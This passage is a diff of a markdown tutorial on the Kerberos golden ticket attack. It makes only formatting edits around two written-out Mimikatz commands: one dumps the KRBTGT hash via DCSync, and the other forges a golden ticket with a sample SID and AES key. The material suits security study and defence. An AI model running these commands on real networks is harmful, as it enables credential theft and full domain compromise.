@@ -21,18 +21,18 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 
 ![AttackFlow](https://en.hackndo.com/assets/uploads/2019/02/goldenticket.png)
 
-### Here is a example attack with Mimikatz:
+### Here is a example attack with Mimikatz:  
 
-1. Compromise the password hash for the KRBTGT account:
+1. Compromise the password hash for the KRBTGT account:  
 
 `mimikatz.exe "lsadump::dcsync /domain:mydomain.com /user:mydomain.com\KRBTGT"`
 
-**Options: **  
-lsadump::dcsync -   
+**Options:**  
+/lsadump::dcsync -   
 /domain — The FQDN of the domain  
 /user — The KRBTGT user  
 
-2. Forge Kerberos tickets:
+2. Forge Kerberos tickets:  
 
 `mimikatz.exe "kerberos::golden /domain:mydomain.com /sid:S-1-5-21-5840559-2756745051-1363507867 /aes256:ffa8bd983a5a03618bdf577c2d79a467265f140ba339b89cc0a9c1bfdb4747f5 /id:500 /user:NonExistentUser /ptt"`
 
